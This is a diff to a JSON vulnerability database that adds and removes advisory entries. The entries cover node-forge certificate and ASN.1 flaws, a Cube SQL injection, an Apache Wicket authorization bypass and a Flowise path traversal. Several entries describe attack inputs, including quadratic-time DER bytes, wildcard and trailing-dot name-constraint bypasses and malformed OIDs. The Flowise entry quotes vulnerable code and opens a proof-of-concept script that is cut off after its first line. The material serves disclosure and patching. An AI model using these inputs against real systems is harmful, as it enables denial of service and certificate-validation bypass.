+        "https://github.com/cube-js/cube/releases/tag/v1.7.12",
+        "https://github.com/advisories/GHSA-2292-gf72-4xc6"
+      ],
+      "patchUrls": [
+        "https://github.com/cube-js/cube/pull/11370",
+        "https://github.com/cube-js/cube/commit/28bf79a409c1fba21e0b84448f03a60a94587e48",
+        "https://github.com/cube-js/cube/commit/5ad0041a1aa7820d16e2566f7ea50ca2227f21c3",
+        "https://github.com/cube-js/cube/commit/5d28530e91a608eba85198735496bd76d66122c9"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/athena-driver",
+          "lt": "1.4.4",
+          "id": "CVE-2026-161196",
+          "ghsaId": "GHSA-2292-gf72-4xc6",
+          "cve": "CVE-2026-161196",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Athena driver via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/athena-driver",
+          "ge": "1.5.0",
+          "lt": "1.6.70",
+          "id": "CVE-2026-161196",
+          "ghsaId": "GHSA-2292-gf72-4xc6",
+          "cve": "CVE-2026-161196",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Athena driver via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/athena-driver",
+          "ge": "1.7.0",
+          "lt": "1.7.12",
+          "id": "CVE-2026-161196",
+          "ghsaId": "GHSA-2292-gf72-4xc6",
+          "cve": "CVE-2026-161196",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Athena driver via a specially crafted request"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0054
+    },
+    {
       "id": "CVE-2026-161176",
       "ghsaId": "GHSA-3rhv-q43w-vpjg",
       "cve": "CVE-2026-161176",
@@ -40783,6 +41209,44 @@
       "epss": 0.0051
     },
     {
+      "id": "CVE-2026-161287",
+      "ghsaId": "GHSA-54mv-5qqw-jjmg",
+      "cve": "CVE-2026-161287",
+      "cwe": "CWE-407",
+      "sev": "high",
+      "summary": "Forge: Denial of service via long host names in X.509 name constraint checks",
+      "description": "### Summary\nIn node-forge 1.4.5, `pki.verifyCertificateChain()` can block for seconds on a certificate chain with a very long host name, if the chain has a CA certificate with name constraints. The chain doesn't need to be trusted, so an unauthenticated TLS peer can send one. Fixed in node-forge 1.4.6. Earlier versions are not affected.\n\n### Details\nThe wildcard checks added in 1.4.5 (GHSA-v534-89xw-5wvm) scanned a host name more often than needed:\n\n- To decide whether a commonName looks like a host name, the position of the first \".\" was searched again for each `*`. This is quadratic in the length of a commonName that consists of `*` characters.\n- For each excluded dNSName subtree, the first label of the host name was found and searched for a wildcard again, and for wildcards a new host name was built. This multiplies the length of the name by the number of subtrees.\n\nThe limit on the number of name constraint checks counts pairs of names and subtrees, not their length, so it doesn't prevent this. The checks run before the chain is found to be untrusted.\n\nWith the fix, the needed parts of each name and subtree are determined once. The results of the checks don't change.\n\n### Patches\nFixed in node-forge 1.4.6.\n\n### Workarounds\nLimit the size of certificates before passing them to `pki.verifyCertificateChain()`. TLS connections (`forge.tls`) have no option for this.\n\n### Proof of concept\nTime for one call to `pki.verifyCertificateChain()` with an untrusted chain (Node.js 24):\n\n| host name | excluded subtrees | 1.4.5 | 1.4.6 |\n|---|---|---|---|\n| 400,000 `*` and `.example.com` | 1 | 3.7 s | 0.03 s |\n| 1,000,000 `a` and `.example.com` | 128,000 | 5.1 s | 0.2 s |\n| `*.`, 200,000 `a` and `.example.com` | 16,000 | 1.5 s | 0.05 s |\n\nThe submitted PoC is in tests/pocs/ghsa-54mv-5qqw-jjmg.js. Regression tests are in tests/unit/x509.js (\"should only scan long host names once\").\n\n### Impact\nApplications that use node-forge 1.4.5 to verify certificate chains from untrusted sources are affected, including `forge.tls` clients, and `forge.tls` servers that request client certificates. An attacker can block the JavaScript thread for seconds with each chain. The chain has a size of several hundred kilobytes to a few megabytes.",
+      "publishedAt": "2026-12-30T00:45:06Z",
+      "updatedAt": "2026-12-30T00:45:09Z",
+      "url": "https://github.com/advisories/GHSA-54mv-5qqw-jjmg",
+      "references": [
+        "https://github.com/digitalbazaar/forge/security/advisories/GHSA-54mv-5qqw-jjmg",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161287",
+        "https://github.com/digitalbazaar/forge/commit/7eac9a33f64075c0f5699fea60a2c491f5a957cf",
+        "https://github.com/digitalbazaar/forge/releases/tag/v1.4.6",
+        "https://github.com/advisories/GHSA-54mv-5qqw-jjmg"
+      ],
+      "patchUrls": [
+        "https://github.com/digitalbazaar/forge/commit/7eac9a33f64075c0f5699fea60a2c491f5a957cf"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "node-forge",
+          "ge": "1.4.5",
+          "lt": "1.4.6",
+          "id": "CVE-2026-161287",
+          "ghsaId": "GHSA-54mv-5qqw-jjmg",
+          "cve": "CVE-2026-161287",
+          "cwe": "CWE-407",
+          "sev": "high",
+          "note": "Forge: Denial of service via long host names in X.509 name constraint checks"
+        }
+      ],
+      "kev": false,
+      "epss": 0.005
+    },
+    {
       "id": "CVE-2026-63488",
       "ghsaId": "GHSA-q49f-qmq2-hgc9",
       "cve": "CVE-2026-63488",
@@ -41710,6 +42174,118 @@
       ],
       "kev": false,
       "epss": 0.0049
+    },
+    {
+      "id": "CVE-2026-161288",
+      "ghsaId": "GHSA-v534-89xw-5wvm",
+      "cve": "CVE-2026-161288",
+      "cwe": "CWE-295",
+      "sev": "high",
+      "summary": "Forge: Name constraints bypass via wildcard dNSNames in verifyCertificateChain()",
+      "description": "### Summary\n`pki.verifyCertificateChain()` compares a wildcard dNSName such as `*.example.com` with excluded name constraint subtrees as written. Under a CA whose excluded subtrees contain `bank.example.com`, a certificate for `*.example.com` was accepted, although host name matching accepts it for `bank.example.com`. A name-constrained CA could therefore issue a certificate usable for a host it is not allowed to certify. Fixed in node-forge 1.4.5.\n\n### Details\nName constraints are enforced in `pki.verifyCertificateChain()` since node-forge 1.4.3 (GHSA-3cc4-3294-vgjf). A dNSName was treated as inside an excluded subtree only if it equals the base or ends with \".\" followed by the base. Host name matching (RFC 6125 section 6.4.3, as in Node.js `tls.checkServerIdentity()` and browsers) lets a wildcard in the left-most label match one label, so `*.example.com` and `ba*.example.com` are valid for `bank.example.com`, but neither was excluded by a `bank.example.com` subtree. A wildcard commonName, which host name matching uses when there is no dNSName subjectAltName, wasn't checked at all.\n\nThe fix rejects a dNSName with a wildcard in its left-most label when the wildcard can match a name in an excluded subtree. Any `*` in that label counts as matching any one label, so some partial wildcards that couldn't match the excluded name (such as `www*.example.com` for `bank.example.com`) are rejected too. An end-entity commonName with a wildcard in its left-most label is now checked as a dNSName when there is no dNSName subjectAltName. Permitted subtrees already compared wildcards as written, which fails closed.\n\n### Patches\nFixed in node-forge 1.4.5.\n\n### Workarounds\nPass an `options.verify` callback to `pki.verifyCertificateChain()` (or `verify` to `forge.tls.createConnection()`) that rejects end-entity certificates with a `*` in a dNSName subjectAltName or commonName when the chain has excluded dNSName constraints.\n\n### Related\n- RFC 5280, section 4.2.1.10 (Name Constraints): https://www.rfc-editor.org/rfc/rfc5280#section-4.2.1.10\n- RFC 6125, section 6.4.3 (Checking of Wildcard Certificates): https://www.rfc-editor.org/rfc/rfc6125#section-6.4.3\n- Related: GHSA-3cc4-3294-vgjf / CVE-2026-125336 (name constraints not enforced, fixed in 1.4.3): https://github.com/digitalbazaar/forge/security/advisories/GHSA-3cc4-3294-vgjf\n\n### Proof of concept\nA root CA issues an intermediate CA certificate with a critical nameConstraints extension that excludes the dNSName `bank.example",
+      "publishedAt": "2026-12-29T23:35:34Z",
+      "updatedAt": "2026-12-29T23:35:37Z",
+      "url": "https://github.com/advisories/GHSA-v534-89xw-5wvm",
+      "references": [
+        "https://github.com/digitalbazaar/forge/security/advisories/GHSA-v534-89xw-5wvm",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161288",
+        "https://github.com/digitalbazaar/forge/commit/75157bcba75996c2aa6cda56fe116cea81ae5d82",
+        "https://github.com/digitalbazaar/forge/releases/tag/v1.4.5",
+        "https://github.com/advisories/GHSA-v534-89xw-5wvm"
+      ],
+      "patchUrls": [
+        "https://github.com/digitalbazaar/forge/commit/75157bcba75996c2aa6cda56fe116cea81ae5d82"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "node-forge",
+          "ge": "1.4.3",
+          "lt": "1.4.5",
+          "id": "CVE-2026-161288",
+          "ghsaId": "GHSA-v534-89xw-5wvm",
+          "cve": "CVE-2026-161288",
+          "cwe": "CWE-295",
+          "sev": "high",
+          "note": "Forge: Name constraints bypass via wildcard dNSNames in verifyCertificateChain()"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0048
+    },
+    {
+      "id": "CVE-2026-161291",
+      "ghsaId": "GHSA-hvfg-x766-5wj9",
+      "cve": "CVE-2026-161291",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "Forge: ASN.1 quadratic parsing time via BIT STRING decoding",
+      "description": "### Summary\n`asn1.fromDer()` bounded its speculative decode of BIT STRING contents by the bytes left in the enclosing structure instead of by the BIT STRING's own length. A BIT STRING whose contents start an indefinite length SEQUENCE made the decoder read all of the following elements before giving up, so a sequence of such BIT STRINGs took quadratic time: an 80 KB input blocks the event loop for over 13 seconds. The fix for GHSA-rhr8-3pm8-cq29 in 1.4.1 limited the depth of this decode but not its length. Fixed in node-forge 1.4.5.\n\n### Details\nBy default (`decodeBitStrings: true`), `asn1.fromDer()` in `lib/asn1.js` tries to decode the contents of every primitive BIT STRING whose unused-bits octet is 0 as ASN.1, and keeps the result only if it uses exactly the BIT STRING's contents. GHSA-rhr8-3pm8-cq29 (node-forge 1.4.1) made this decode respect `maxDepth` and decode only one level of BIT STRINGs, but the decode was still given the number of unread bytes in the enclosing structure as its limit, not the BIT STRING's length.\n\nWhen the contents start the header of an indefinite length constructed value, such as `00 30 80`, the decode reads every following element of the enclosing structure as a child of that value until the structure ends, then discards the result and restores the read position. The next BIT STRING does the same. A SEQUENCE of N five-byte BIT STRINGs `03 03 00 30 80` therefore costs O(N^2): 20 KB took 0.9 s, 40 KB 3.4 s and 80 KB 13.6 s (Node.js 24). The same holds for SET and context-specific headers (`31 80`, `a0 80`).\n\nThis affects every API that parses DER or PEM with default options before validating the structure, including `pki.certificateFromPem()`, `pki.certificateFromAsn1()` input, private and public key, CSR, PKCS#7 and PKCS#12 parsing, and certificates received from a peer in `forge.tls`. Parsing is synchronous, so the event loop is blocked for the whole time.\n\nThe fix bounds the decode by the BIT STRING's own contents. Decoded results are unchanged; 80 KB of the same input parses in about 0.1 s.\n\n### Patches\nFixed in node-forge 1.4.5.\n\n### Workarounds\nLimit the size of DER and PEM input before parsing it, or call `asn1.fromDer(der, {decodeBitStrings: false})` where encapsulated BIT STRING contents are not needed. The `pki` and `forge.tls` functions use the default and cannot be changed this way.\n\n### Related\n- Related: GHSA-rhr8-3pm8-cq29 / CVE-2026-119191 (BIT STRING decoding resource exhaustion, fixed in 1.4.1): https://github",
+      "publishedAt": "2026-12-29T23:34:48Z",
+      "updatedAt": "2026-12-29T23:34:52Z",
+      "url": "https://github.com/advisories/GHSA-hvfg-x766-5wj9",
+      "references": [
+        "https://github.com/digitalbazaar/forge/security/advisories/GHSA-hvfg-x766-5wj9",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161291",
+        "https://github.com/digitalbazaar/forge/commit/2d21aabdc1f2d98b9e62c771647202676f0e6130",
+        "https://github.com/digitalbazaar/forge/releases/tag/v1.4.5",
+        "https://github.com/advisories/GHSA-hvfg-x766-5wj9"
+      ],
+      "patchUrls": [
+        "https://github.com/digitalbazaar/forge/commit/2d21aabdc1f2d98b9e62c771647202676f0e6130"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "node-forge",
+          "lt": "1.4.5",
+          "id": "CVE-2026-161291",
+          "ghsaId": "GHSA-hvfg-x766-5wj9",
+          "cve": "CVE-2026-161291",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "Forge: ASN.1 quadratic parsing time via BIT STRING decoding"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0048
+    },
+    {
+      "id": "CVE-2026-161304",
+      "ghsaId": "GHSA-fmgx-xj44-xhxr",
+      "cve": "CVE-2026-161304",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "Forge: RSA public-key operations accept keys of any size",
+      "description": "### Summary\nRSA public-key operations in node-forge (`verify()` and `encrypt()`) took time that grows with the sizes of the key's public exponent and modulus, with no limit, and the keys often come from untrusted input. `pki.verifyCertificateChain()` checks each certificate's signature with the issuer key from the supplied chain before it decides whether the chain is trusted, so one certificate with a 2048-bit modulus and a 65537-bit public exponent (11 KB) blocked the event loop for about 2 seconds, and larger keys for minutes. Fixed in node-forge 1.4.5, which applies OpenSSL's limits.\n\n### Details\nEvery RSA public-key operation in `lib/rsa.js` computes `x.modPow(e, n)` in pure JavaScript. The time grows linearly with the number of bits in the public exponent `e` and roughly quadratically with the size of the modulus `n`. Neither was limited: `pki.publicKeyFromAsn1()`, `pki.certificateFromAsn1()` and `pki.setRsaPublicKey()` accept any values, and `verify()` and `encrypt()` used them as given.\n\nThe keys are often attacker-controlled:\n- `pki.verifyCertificateChain()` verifies each certificate's signature with the public key of the next certificate in the supplied chain, or with the certificate's own key when it is self-issued, before deciding whether the chain is trusted. The work is done even though the chain is rejected afterwards.\n- `forge.tls` verifies the peer's certificate chain during the handshake: in a client, and in a server with `verifyClient` enabled.\n- `csr.verify()` verifies a CSR with the key it contains.\n\nMeasured on Node.js 24 with a 2048-bit modulus, one signature check took 0.1 s with a 4096-bit exponent, 0.45 s with 16384 bits, and 1.8 s with 65537 bits (an 11 KB certificate). The cost keeps growing with the input size: a 1 MB certificate blocks for minutes.\n\nnode-forge 1.4.5 applies OpenSSL's limits to public-key operations: a modulus of at most 16384 bits, and a public exponent less than the modulus and of at most 64 bits when the modulus is larger than 3072 bits. Keys outside them throw an `Error`; in certificate chain verification the certificate fails with \"Certificate signature is invalid.\", and a TLS client fails the handshake with a `bad_certificate` alert. OpenSSL, and so Node.js `crypto`, already refuses these keys.\n\n### Patches\nFixed in node-forge 1.4.5.\n\n### Workarounds\nCheck the size of RSA public keys before verifying with them or encrypting to them (for example, `key.n.bitLength() <= 16384` and `key.e.bitLength() <= 64`), ",
+      "publishedAt": "2026-12-29T23:30:19Z",
+      "updatedAt": "2026-12-29T23:30:22Z",
+      "url": "https://github.com/advisories/GHSA-fmgx-xj44-xhxr",
+      "references": [
+        "https://github.com/digitalbazaar/forge/security/advisories/GHSA-fmgx-xj44-xhxr",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161304",
+        "https://github.com/digitalbazaar/forge/commit/9884633e68ff7f665153d7441db0a00133c110d8",
+        "https://github.com/digitalbazaar/forge/releases/tag/v1.4.5",
+        "https://github.com/advisories/GHSA-fmgx-xj44-xhxr"
+      ],
+      "patchUrls": [
+        "https://github.com/digitalbazaar/forge/commit/9884633e68ff7f665153d7441db0a00133c110d8"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "node-forge",
+          "lt": "1.4.5",
+          "id": "CVE-2026-161304",
+          "ghsaId": "GHSA-fmgx-xj44-xhxr",
+          "cve": "CVE-2026-161304",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "Forge: RSA public-key operations accept keys of any size"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0048
     },
     {
       "id": "CVE-2026-161164",
@@ -50981,6 +51557,43 @@
       "epss": 0.004
     },
     {
+      "id": "CVE-2026-161305",
+      "ghsaId": "GHSA-c8g7-6j84-27x3",
+      "cve": "CVE-2026-161305",
+      "cwe": "CWE-20",
+      "sev": "low",
+      "summary": "Forge: ASN.1 OID arcs not validated as decimal numbers in asn1.oidToDer",
+      "description": "### Summary\n`asn1.oidToDer()` read each arc of an OID string with `parseInt()`, so arcs with trailing characters, a minus sign, spaces, leading zeros or no digits were encoded as a different OID, e.g. `2.5.29.19abc` as basicConstraints (`2.5.29.19`). This can bypass OID-based decisions an application makes on the string before node-forge encodes it. The fix for GHSA-4642-5mcj-2rqw in 1.4.1 only checked the range of the first two arcs. Fixed in node-forge 1.4.5.\n\n### Details\n`asn1.oidToDer()` in `lib/asn1.js` converts a dotted OID string to DER. It parsed every arc with `parseInt(arc, 10)`, which skips leading spaces, accepts a sign, stops at the first character that isn't a digit, and returns `NaN` when there are no digits. Later arcs were only checked against a 32-bit upper bound, which `NaN` and negative values pass, and the encoder then coerced them to unsigned 32-bit values. Since 1.4.1 (GHSA-4642-5mcj-2rqw) the first two arcs are range-checked, but as parsed numbers, not as text. As a result, strings that are not the OID were encoded as its DER:\n\n- `1.2.840.113549.1.1.11abc` as sha256WithRSAEncryption (`1.2.840.113549.1.1.11`)\n- `2.5.29.19abc` as basicConstraints (`2.5.29.19`)\n- `1.2.840.113549.1.1.-3` as `1.2.840.113549.1.1.4294967293`\n- `1.2.3.abc`, `1.2.3.` and `1.2.3.0x10` as `1.2.3.0`; `1.2..3` as `1.2.0.3`\n- `1.2.03`, `1.2.+3`, `1.2. 3`, `1.2abc.3`, `01.2.3` and ` 1.2.3` as `1.2.3`\n\nEvery node-forge function that encodes an OID string goes through `oidToDer()`, including certificate and CSR extension `id`s and attribute `type`s, and PKCS#7 and PKCS#12 content and attribute types.\n\nThe fix requires the string to be two or more arcs of ASCII digits without leading zeros, separated by dots; anything else throws \"Invalid OID; expected two or more decimal arcs separated by dots.\". The first-two-arc range check and the 32-bit limit are unchanged.\n\n### Patches\nFixed in node-forge 1.4.5.\n\n### Workarounds\nBefore passing an OID string from untrusted input to node-forge, check it against `/^(0|[1-9][0-9]*)(\\.(0|[1-9][0-9]*))+$/`, or compare it with the result of `forge.asn1.derToOid(forge.asn1.oidToDer(oid))` and reject it if they differ.\n\n### Related\n- ITU-T X.690, section 8.19 (Encoding of an object identifier value): https://www.itu.int/rec/T-REC-X.690\n- GHSA-4642-5mcj-2rqw / CVE-2026-118775 (out of range first arcs, fixed in 1.4.1): https://github.com/digitalbazaar/forge/security/advisories/GHSA-4642-5mcj-2rqw\n- GHSA-65ch-62r8-g69g / CVE-2025-66030 (ar",
+      "publishedAt": "2026-12-29T23:30:55Z",
+      "updatedAt": "2026-12-29T23:30:58Z",
+      "url": "https://github.com/advisories/GHSA-c8g7-6j84-27x3",
+      "references": [
+        "https://github.com/digitalbazaar/forge/security/advisories/GHSA-c8g7-6j84-27x3",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161305",
+        "https://github.com/digitalbazaar/forge/commit/34cf392ecbe5a04f7ce82e175de46d27e1ca9d3a",
+        "https://github.com/digitalbazaar/forge/releases/tag/v1.4.5",
+        "https://github.com/advisories/GHSA-c8g7-6j84-27x3"
+      ],
+      "patchUrls": [
+        "https://github.com/digitalbazaar/forge/commit/34cf392ecbe5a04f7ce82e175de46d27e1ca9d3a"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "node-forge",
+          "lt": "1.4.5",
+          "id": "CVE-2026-161305",
+          "ghsaId": "GHSA-c8g7-6j84-27x3",
+          "cve": "CVE-2026-161305",
+          "cwe": "CWE-20",
+          "sev": "low",
+          "note": "Forge: ASN.1 OID arcs not validated as decimal numbers in asn1.oidToDer"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0039
+    },
+    {
       "id": "CVE-2026-161318",
       "ghsaId": "GHSA-3749-gxg9-4qm7",
       "cve": "CVE-2026-161318",
@@ -51761,6 +52374,44 @@
       ],
       "kev": false,
       "epss": 0.0039
+    },
+    {
+      "id": "CVE-2026-161290",
+      "ghsaId": "GHSA-g43v-85q5-vxpx",
+      "cve": "CVE-2026-161290",
+      "cwe": "CWE-295",
+      "sev": "high",
+      "summary": "Forge: Name constraints bypass via a trailing dot in host names in verifyCertificateChain()",
+      "description": "### Summary\n`pki.verifyCertificateChain()` compares host names with name constraints literally. A fully qualified host name with a trailing dot, such as `evil.com.`, is the same host as `evil.com` for host name matching, but it was not matched by an excluded subtree for `evil.com`. A name-constrained CA could therefore issue a certificate for a host it is not allowed to certify. Fixed in node-forge 1.4.5.\n\n### Details\nName constraints are enforced in `pki.verifyCertificateChain()` since node-forge 1.4.3 (GHSA-3cc4-3294-vgjf). The dNSName, rfc822Name and uniformResourceIdentifier checks compared the host name in the certificate with the constraint's base as written (lowercased). A trailing dot marks a fully qualified name, and host name matching ignores it: Node.js `tls.checkServerIdentity('evil.com', cert)` accepts a certificate whose subjectAltName is `evil.com.`. Under a CA whose excluded subtrees contain `evil.com`, node-forge accepted:\n\n- a dNSName `evil.com.` or `www.evil.com.`;\n- an rfc822Name `a@evil.com.`;\n- a uniformResourceIdentifier with the host `www.evil.com.` (excluded `.evil.com`);\n- an end-entity commonName `evil.com.` with no dNSName subjectAltName, which wasn't recognized as a host name and so wasn't checked.\n\nAn excluded base written with a trailing dot (`evil.com.`) likewise didn't exclude `evil.com`.\n\nThe fix compares host names in names and in constraint bases without one trailing dot, and checks a commonName with one trailing dot as a host name. A host name that is `.` or ends with `..` can't be compared and fails verification as unsupported when constraints of its type apply. Permitted subtrees already rejected names with a trailing dot; such names are now accepted when they are within a permitted subtree.\n\n### Patches\nFixed in node-forge 1.4.5.\n\n### Workarounds\nPass an `options.verify` callback to `pki.verifyCertificateChain()` (or `verify` to `forge.tls.createConnection()`) that rejects end-entity certificates whose dNSName, rfc822Name or URI subjectAltNames, or whose commonName, end with a dot, when the chain has name constraints.\n\n### Related\n- RFC 5280, section 4.2.1.10 (Name Constraints): https://www.rfc-editor.org/rfc/rfc5280#section-4.2.1.10\n- GHSA-3cc4-3294-vgjf / CVE-2026-125336 (name constraints not enforced, fixed in 1.4.3): https://github.com/digitalbazaar/forge/security/advisories/GHSA-3cc4-3294-vgjf\n\n### Proof of concept\nA root CA issues an intermediate CA certificate with a critical nameConstraints extension that exc",
+      "publishedAt": "2026-12-29T23:36:24Z",
+      "updatedAt": "2026-12-29T23:37:18Z",
+      "url": "https://github.com/advisories/GHSA-g43v-85q5-vxpx",
+      "references": [
+        "https://github.com/digitalbazaar/forge/security/advisories/GHSA-g43v-85q5-vxpx",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161290",
+        "https://github.com/digitalbazaar/forge/commit/0653709cb4f512a40cc41973a04fc16dbff6c65f",
+        "https://github.com/digitalbazaar/forge/releases/tag/v1.4.5",
+        "https://github.com/advisories/GHSA-g43v-85q5-vxpx"
+      ],
+      "patchUrls": [
+        "https://github.com/digitalbazaar/forge/commit/0653709cb4f512a40cc41973a04fc16dbff6c65f"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "node-forge",
+          "ge": "1.4.3",
+          "lt": "1.4.5",
+          "id": "CVE-2026-161290",
+          "ghsaId": "GHSA-g43v-85q5-vxpx",
+          "cve": "CVE-2026-161290",
+          "cwe": "CWE-295",
+          "sev": "high",
+          "note": "Forge: Name constraints bypass via a trailing dot in host names in verifyCertificateChain()"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0038
     },
     {
       "id": "CVE-2026-161319",
@@ -56566,706 +57217,6 @@
       ],
       "kev": false,
       "epss": 0.0034
-    },
-    {
-      "id": "CVE-2026-82704",
-      "ghsaId": "GHSA-6m6x-fvwc-5g3p",
-      "cve": "CVE-2026-82704",
-      "cwe": "CWE-862",
-      "sev": "medium",
-      "summary": "Apache Wicket: A listener is invoked on a page instance the request itself created and never configured",
-      "description": "org.apache.wicket.core.request.handler.ListenerRequestHandler invokes an IRequestListener only when org.apache.wicket.Component#canCallListener() allows it, and that method is isEnabledInHierarchy() && isVisibleInHierarchy(). The visibility half reads a flag that carries the outcome of IAuthorizationStrategy#isActionAuthorized() for the Component.RENDER action, and that flag is written in one place only, Component#configure(), during the render phase. A listener URL built by a subclass of org.apache.wicket.core.request.mapper.AbstractBookmarkableMapper carries the page identifier and the component path in a single parameter, and the page identifier may be empty. When it is, a new page instance is constructed, PageProvider#wasExpired() is false because no identifier was supplied, and PageAndComponentProvider#getComponent() finds the component directly on the new instance, so neither a render pass nor Component#configure() runs before the listener is invoked. The flag therefore still holds its constructor default, the component counts as visible, and the listener of a component the authorization strategy denied RENDER for is executed. The same request also skips Component#onConfigure(), so visibility and enablement an application sets there are not applied either.\n\nThere are two ways to reach this, and neither requires anything but a request. On a page that is stateful, the caller omits the page identifier from a listener URL that would otherwise carry it. On a page that Wicket considers stateless, nothing has to be altered at all: Wicket itself writes listener URLs without a page identifier for such pages, and a component the strategy denies RENDER for is treated as stateless and therefore does not keep the page stateful, so denying RENDER can itself produce the page-id-less form. The second route has never been refused. The ENABLE decision of IAuthorizationStrategy is consulted on every invocation and still refuses, as does a request that supplies the real identifier of a page instance that has already been rendered; a component the application disabled in Component#onConfigure() is protected by neither, because that callback has not run.\n\nAn application is affected where it withholds an individual component from the caller, either by denying the RENDER action through IAuthorizationStrategy, including through the MetaDataRoleAuthorizationStrategy and AuthorizeAction facilities of wicket-auth-roles, or by setting the component's visibility or enabled flag i",
-      "publishedAt": "2026-11-02T00:30:25Z",
-      "updatedAt": "2026-12-23T19:21:28Z",
-      "url": "https://github.com/advisories/GHSA-6m6x-fvwc-5g3p",
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-82704",
-        "https://lists.apache.org/thread.html/yrtov7vfmj7c7wl7j1tt0dsv2t0zwy9b",
-        "https://github.com/apache/wicket/commit/08fb8f956b8287bd23aa1f86bfdb271ad2271643",
-        "https://github.com/apache/wicket/commit/63a66804e49cfb014b4ba8c05a8649b88939d2ab",
-        "https://github.com/apache/wicket/commit/c45bdff7cc2c602d179cba5009951507774f6550",
-        "https://github.com/apache/wicket/releases/tag/rel/wicket-10.12.0",
-        "https://github.com/apache/wicket/releases/tag/rel/wicket-8.20.0",
-        "https://github.com/apache/wicket/releases/tag/rel/wicket-9.25.0",
-        "https://github.com/advisories/GHSA-6m6x-fvwc-5g3p"
-      ],
-      "patchUrls": [
-        "https://github.com/apache/wicket/commit/08fb8f956b8287bd23aa1f86bfdb271ad2271643",
-        "https://github.com/apache/wicket/commit/63a66804e49cfb014b4ba8c05a8649b88939d2ab",
-        "https://github.com/apache/wicket/commit/c45bdff7cc2c602d179cba5009951507774f6550"
-      ],
-      "packages": [
-        {
-          "ecosystem": "maven",
-          "name": "org.apache.wicket:wicket-core",
-          "ge": "8.0.0",
-          "lt": "8.20.0",
-          "id": "CVE-2026-82704",
-          "ghsaId": "GHSA-6m6x-fvwc-5g3p",
-          "cve": "CVE-2026-82704",
-          "cwe": "CWE-862",
-          "sev": "medium",
-          "note": "Apache Wicket: A listener is invoked on a page instance the request itself created and never configured"
-        },
-        {
-          "ecosystem": "maven",
-          "name": "org.apache.wicket:wicket-core",
-          "ge": "9.0.0",
-          "lt": "9.25.0",
-          "id": "CVE-2026-82704",
-          "ghsaId": "GHSA-6m6x-fvwc-5g3p",
-          "cve": "CVE-2026-82704",
-          "cwe": "CWE-862",
-          "sev": "medium",
-          "note": "Apache Wicket: A listener is invoked on a page instance the request itself created and never configured"
-        },
-        {
-          "ecosystem": "maven",
-          "name": "org.apache.wicket:wicket-core",
-          "ge": "10.0.0",
-          "lt": "10.12.0",
-          "id": "CVE-2026-82704",
-          "ghsaId": "GHSA-6m6x-fvwc-5g3p",
-          "cve": "CVE-2026-82704",
-          "cwe": "CWE-862",
-          "sev": "medium",
-          "note": "Apache Wicket: A listener is invoked on a page instance the request itself created and never configured"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-56273",
-      "ghsaId": "GHSA-w6v6-49gh-mc9w",
-      "cve": "CVE-2026-56273",
-      "cwe": "CWE-22",
-      "sev": "medium",
-      "summary": "Flowise: Path Traversal in Vector Store basePath",
-      "description": "## Summary\n\nThe Faiss and SimpleStore (LlamaIndex) vector store implementations accept a `basePath` parameter from user-controlled input and pass it directly to filesystem write operations without any sanitization. An authenticated attacker can exploit this to write vector store data to arbitrary locations on the server filesystem.\n\n## Vulnerability Details\n\n| Field | Value |\n|-------|-------|\n| Affected File | `packages/components/nodes/vectorstores/Faiss/Faiss.ts` (lines 79, 91) |\n| Affected File | `packages/components/nodes/vectorstores/SimpleStore/SimpleStore.ts` (lines 83-104) |\n\n## Prerequisites\n\n1. **Authentication**: Valid API token with `documentStores:upsert-config` permission\n2. **Document Store**: An existing Document Store with at least one processed chunk\n3. **Embedding Credentials**: Valid embedding provider credentials (e.g., OpenAI API key)\n\n## Root Cause\n\n### Faiss (`Faiss.ts`)\n\n```typescript\nasync upsert(nodeData: INodeData): Promise<Partial<IndexingResult>> {\n    const basePath = nodeData.inputs?.basePath as string  // User-controlled\n    // ...\n    const vectorStore = await FaissStore.fromDocuments(finalDocs, embeddings)\n    await vectorStore.save(basePath)  // Direct filesystem write, no validation\n}\n```\n\n### SimpleStore (`SimpleStore.ts`)\n\n```typescript\nasync upsert(nodeData: INodeData): Promise<Partial<IndexingResult>> {\n    const basePath = nodeData.inputs?.basePath as string  // User-controlled\n    \n    let filePath = ''\n    if (!basePath) filePath = path.join(getUserHome(), '.flowise', 'llamaindex')\n    else filePath = basePath  // Used directly without sanitization\n    \n    const storageContext = await storageContextFromDefaults({ persistDir: filePath })  // Writes to arbitrary path\n}\n```\n\n## Impact\n\nAn authenticated attacker can:\n\n1. **Write files to arbitrary locations** on the server filesystem\n2. **Overwrite existing files** if the process has write permissions\n3. **Potential for code execution** by writing to web-accessible directories or startup scripts\n4. **Data exfiltration** by writing to network-mounted filesystems\n\n## Proof of Concept\n\n### poc.py\n\n```python\n#!/usr/bin/env 